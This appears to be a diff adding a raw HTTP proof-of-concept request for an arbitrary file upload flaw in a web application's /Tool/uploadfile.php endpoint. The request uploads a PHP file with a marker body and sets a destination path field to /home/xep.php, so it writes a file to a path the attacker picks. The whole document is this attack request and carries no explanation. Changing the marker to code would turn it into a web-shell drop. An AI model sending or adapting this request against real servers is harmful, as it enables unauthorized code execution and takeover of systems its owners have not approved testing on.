@@ -1,0 +1,28 @@
+POST /Tool/uploadfile.php HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Connection: keep-alive
+Content-Length: 304
+Content-Type: multipart/form-data; boundary=f44491ed37caac710dc735c0f62916b9
+Cookie: PHPSESSID=fd847fe4280e50c2c3855ffdee69b8f8
+Origin: http://[REDACTED]
+Referer: http://[REDACTED]/Tool/uploadfile.php
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/117.0
+
+--f44491ed37caac710dc735c0f62916b9
+Content-Disposition: form-data; name="file_upload"; filename="contents.php"
+Content-Type: application/octet-stream
+
+testxep
+--f44491ed37caac710dc735c0f62916b9
+Content-Disposition: form-data; name="txt_path"
+
+/home/xep.php
+--f44491ed37caac710dc735c0f62916b9--
